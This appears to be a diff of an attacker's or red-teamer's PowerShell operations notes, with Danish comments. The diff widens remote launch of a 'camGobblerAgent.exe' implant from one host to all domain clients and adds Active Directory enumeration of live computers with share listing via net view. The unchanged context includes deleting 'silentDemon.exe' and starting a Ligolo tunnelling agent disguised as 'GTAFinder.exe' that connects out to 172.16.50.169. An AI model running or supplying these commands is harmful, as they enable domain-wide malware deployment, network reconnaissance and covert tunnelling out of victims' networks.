@@ -104,7 +104,7 @@ Invoke-Command -ComputerName $clients -Credential $cred -ScriptBlock {
 rm silentDemon.exe
 
 RUN CAMGOBBLER-REMOTE:
-Invoke-Command -ComputerName SOC-01 -Credential $cred -ScriptBlock {
+Invoke-Command -ComputerName $clients -Credential $cred -ScriptBlock {
     param($c)
     Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{
         CommandLine = "C:\camGobblerAgent.exe"
@@ -170,6 +170,32 @@ foreach ($hostName in $hosts) {
     Write-Host "`n---- $hostName ----" -ForegroundColor Cyan
     net view "\\$hostName" 2>$null
 }
+------------------------------------------
+$searcher = [adsisearcher]"(&(objectCategory=computer)(!(userAccountControl:1.2.840.113556.1.4.803:=2)))"
+$searcher.PageSize = 1000
+$null = $searcher.PropertiesToLoad.Add("dnshostname")
+
+$hosts = $searcher.FindAll() | ForEach-Object {
+    $_.Properties["dnshostname"]
+} | Where-Object { $_ }   # filtrer tomme værdier væk
+
+foreach ($hostName in $hosts) {
+    $job = Start-Job -ArgumentList $hostName -ScriptBlock {
+        param($h)
+        Write-Host "`n---- $h ----" -ForegroundColor Cyan
+        net view "\\$h" 2>$null
+    }
+
+    if (Wait-Job $job -Timeout 2) {
+        Receive-Job $job
+    } else {
+        Stop-Job $job
+        Write-Warning "Timeout på $hostName"
+    }
+
+    Remove-Job $job -Force
+}
+
 
 Start Ligolo-Agent
 start-process -FilePath "C:\DataFolder\GTAFinder.exe" -ArgumentList @("-connect 172.16.50.169:11601", "-ignore-cert") -NoNewWindow
